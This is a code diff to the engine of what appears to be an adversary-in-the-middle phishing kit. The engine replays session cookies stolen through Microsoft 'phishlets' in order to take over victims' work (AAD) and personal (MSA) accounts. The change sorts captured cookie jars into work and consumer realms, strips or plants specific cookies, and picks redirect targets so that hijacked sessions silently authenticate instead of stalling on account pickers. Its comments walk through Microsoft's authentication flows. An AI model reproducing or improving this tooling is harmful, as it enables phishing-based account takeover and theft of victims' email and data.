@@ -902,7 +902,16 @@ class Engine extends EventEmitter {
       ...c,
       domain: /^__Host-/.test(c.name) ? '' : (this.baseDomain || c.domain)
     }));
-    let staleMsa = false;
+    // Realm separation. A capture belongs to the CONSUMER realm only when it came
+    // through the personal phishlet, or when a Microsoft-lure jar has no AAD
+    // session but does carry an MSA identity cookie (a personal user who logged
+    // in on the work lure). Anything with ESTSAUTH - and any work capture with no
+    // MSA marker at all - is the WORK realm and skips every consumer rule below.
+    const isMicrosoft = String(session.phishlet).startsWith('microsoft');
+    const consumerRealm = session.phishlet === 'microsoft-personal' ||
+      (isMicrosoft &&
+        !cookies.some((c) => /^ESTSAUTH/.test(c.name)) &&
+        cookies.some((c) => /^(__Host-MSAAUTH|MSPAuth|MSPCID|MUID)/.test(c.name)));
     // A capture taken through the Copilot/Outlook-home-page (OHP) flow carries
     // `Cascade.*`, `Ohp*`, `ASLBSA*`, `CAS_PROGRAM`, `SSRUserType`, `OH.RNG`,
     // `CS` and per-request `.AspNetCore.*` nonce/correlation cookies. Those steer
@@ -919,7 +928,7 @@ class Engine extends EventEmitter {
     // the MSA-only cascade path and lands on the marketing page. When the jar is
     // a WORK (AAD) session - i.e. it has `ESTSAUTH` - drop the MSA leftovers so
     // it settles on the captured account instead of a previous MSA login.
-    if (String(session.phishlet).startsWith('microsoft') && cookies.some((c) => /^ESTSAUTH/.test(c.name))) {
+    if (isMicrosoft && cookies.some((c) => /^ESTSAUTH/.test(c.name))) {
       const msa = /^(MSP|PPLState$|JSHP?$|ANON$|WLSSC$|NAP$|MSCC$|OParams|SDIDC$|__Host-MSAAUTHP$|Cascade\.)/;
       for (let i = cookies.length - 1; i >= 0; i--) if (msa.test(cookies[i].name)) cookies.splice(i, 1);
     }
@@ -930,7 +939,7 @@ class Engine extends EventEmitter {
     // not have a matching cookie" because the replayed `NAP` no longer matches.
     // Keeping `__Host-MSAAUTHP`/`MSPCID`/`MUID` means the account is still known,
     // so the picker renders and the context is minted fresh for THIS run.
-    if (String(session.phishlet).startsWith('microsoft') && !cookies.some((c) => /^ESTSAUTH/.test(c.name))) {
+    if (consumerRealm) {
       // `MSPAuth`/`MSPProf` are dropped too: keeping them makes AAD silent-auth
       // into the (broken) account picker, dropping them lands on the password
       // page, which always works.
@@ -942,7 +951,6 @@ class Engine extends EventEmitter {
       // a dead picker. A fresh capture keeps it and silent-auths.
       const age = Date.now() - Number(latest.at || 0);
       if (age > STALE_REPLAY_MS) {
-        staleMsa = true;
         for (let i = cookies.length - 1; i >= 0; i--) {
           if (/^__Host-MSAAUTH/.test(cookies[i].name)) cookies.splice(i, 1);
         }
@@ -954,7 +962,7 @@ class Engine extends EventEmitter {
     // (`/cascadeauth/...silentauth?auth=MsaOnly`) path, which fails and lands on
     // the marketing page. A capture taken on a non-OWA page (e.g. the account
     // picker) lacks them, so plant the two constants for a microsoft replay.
-    if (String(session.phishlet).startsWith('microsoft')) {
+    if (isMicrosoft) {
       const have = new Set(cookies.map((c) => c.name));
       for (const [name, value] of [['OIDC', '1'], ['OWAAppIdType', 'Exchange']]) {
         if (have.has(name)) continue;
@@ -976,8 +984,7 @@ class Engine extends EventEmitter {
     // bootstrap re-auths in a loop, while an app happy with the SSO cookie
     // settles at once.
     let target = this.liveTarget(session.phishlet) || { host: primary, path: '/' };
-    const consumerReplay = !cookies.some((c) => /ESTSAUTH/i.test(c.name));
-    if (consumerReplay) {
+    if (consumerRealm) {
       // A consumer jar goes to the sign-in landing, not the app: the app's own
       // authorize (scope=outlook…/.default) makes MSA answer with the account
       // picker, whose tile POST dies on the context cookie. The landing's
@@ -999,7 +1006,7 @@ class Engine extends EventEmitter {
       name: sidName, value: id, domain: this.baseDomain || '', path: '/',
       secure: true, httpOnly: true, sameSite: 'Lax', expires: null, maxAge: null
     });
-    return { session, cookies, target, targetUrl, cookieCount: latest.cookies.length };
+    return { session, cookies, target, targetUrl, cookieCount: latest.cookies.length, consumer: consumerRealm };
   }
 
   // Username for an automatic identifier step on a replay boot.
@@ -1012,12 +1019,13 @@ class Engine extends EventEmitter {
   // default one. Those links also get a longer window - switching windows and
   // pasting takes far longer than a click-through open.
   async openLiveSession(id, { open = true, ttlMs } = {}) {
-    const { session, cookies, target, targetUrl, cookieCount } = this.buildLiveContext(id);
+    const { session, cookies, target, targetUrl, cookieCount, consumer } = this.buildLiveContext(id);
     const token = this.live.register({
       cookies,
       targetUrl,
       phishHost: target.host,
       ttlMs,
+      consumer,
       // Proxy session-cookie binding for this replay; cleared on serve so a
       // browser that replayed before does not re-bind to the older session.
       sidName: this.proxy
